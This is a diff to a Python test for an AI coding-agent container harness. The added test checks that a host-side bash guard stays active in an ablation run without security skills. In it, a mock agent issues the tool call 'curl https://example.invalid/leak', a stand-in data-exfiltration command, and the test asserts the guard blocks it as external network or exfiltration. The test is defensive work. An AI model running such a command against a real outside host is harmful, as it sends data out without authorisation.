@@ -610,10 +610,60 @@ def test_run_container_task_hook_enforces_loopback_and_streams_patch(
 
     assert meta["cve_id"] == "CVE-2026-0001"
     assert meta["use_pi_tenon"] is True
+    assert meta["host_safety_guard"] is True
     assert meta["exit_code"] == 0
     assert meta["settled"] is True
     assert meta["patch_bytes"] > 0
     assert "SELECT name, role FROM users WHERE name = ?" in captured_patch["text"]
+
+    # Vanilla container ablation keeps defensive-bash-guard active by default on host
+    # while stripping loop-breaker, verification-gate, and all 4 AppSec skills.
+    def vanilla_handler(_req: dict[str, Any], turn: int) -> MockTurnResponse:
+        if turn == 0:
+            return MockTurnResponse(
+                tool_calls=(
+                    MockToolCall(
+                        id="call_vanilla_curl",
+                        name="bash",
+                        arguments={"command": "curl https://example.invalid/leak"},
+                    ),
+                )
+            )
+        return MockTurnResponse(content="Vanilla container check complete.")
+
+    with MockOpenAIServer(vanilla_handler) as srv2:
+        vanilla_meta = run_container_task(
+            container="tenon-pe-mock-2",
+            workdir="/workspace/app",
+            prompt="Inspect repository.",
+            backend_url=srv2.base_url,
+            model=srv2.model_id,
+            ssh_host=None,
+            cve_id="CVE-2026-0002",
+            use_pi_tenon=False,
+            timeout_s=60,
+        )
+        first_req2 = srv2.recorded_requests[0]
+        sys_blob2 = "\n".join(
+            str(m.get("content", ""))
+            for m in first_req2.get("messages", [])
+            if m.get("role") == "system"
+        )
+        tool_names2 = {
+            t["function"]["name"]
+            for t in first_req2.get("tools", [])
+            if isinstance(t, dict) and isinstance(t.get("function"), dict)
+        }
+
+    assert vanilla_meta["use_pi_tenon"] is False
+    assert vanilla_meta["host_safety_guard"] is True
+    assert vanilla_meta["exit_code"] == 0
+    assert tool_names2 == {"read", "bash", "edit", "write"}
+    assert "sast-triage" not in sys_blob2
+    assert vanilla_meta["loop_breaker_events"] == []
+    assert vanilla_meta["verification_reports"] == []
+    assert len(vanilla_meta["bash_guard_blocks"]) == 1
+    assert vanilla_meta["bash_guard_blocks"][0]["category"] == "external_network_or_exfiltration"
 
 
 @pytest.mark.skipif(not _has_real_pi(), reason="pi CLI not installed")
